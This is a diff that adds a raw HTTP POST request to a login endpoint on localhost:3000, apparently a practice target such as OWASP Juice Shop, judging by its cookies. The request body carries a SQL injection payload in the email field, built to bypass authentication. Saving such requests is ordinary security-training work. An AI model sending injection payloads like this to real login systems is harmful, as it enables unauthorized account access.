@@ -1,0 +1,18 @@
+POST /rest/user/login HTTP/1.1
+Host: localhost:3000
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0
+Accept: application/json, text/plain, */*
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Content-Type: application/json
+Content-Length: 48
+Origin: http://localhost:3000
+Connection: keep-alive
+Referer: http://localhost:3000/
+Cookie: language=en; welcomebanner_status=dismiss; continueCode=EOurhLtmCDiLSQHmt5c6IETPiLfEHLhYtpEu66hY1t1rIBOTO4sLxHbluLVhVkIgnF4Kt65cY1SLgUXZubbIjysMBFEDfM4HlNu5BFy4t5VfbpsEn; cookieconsent_status=dismiss; continueCodeFindIt=GldbBKJzQPNyeLkY1w8OECQH2ocdRuDgIzefjNh3wZn9DOapRVM63q52og7r; continueCodeFixIt=k7o2l07nmYoMODVLNJyrq5lWQ4Pz1OqA38bEjd9wvB6XgGpk0Z2ReKMNXPwy
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+
+{"email":"test' OR 1=1; --","password":"123456"}
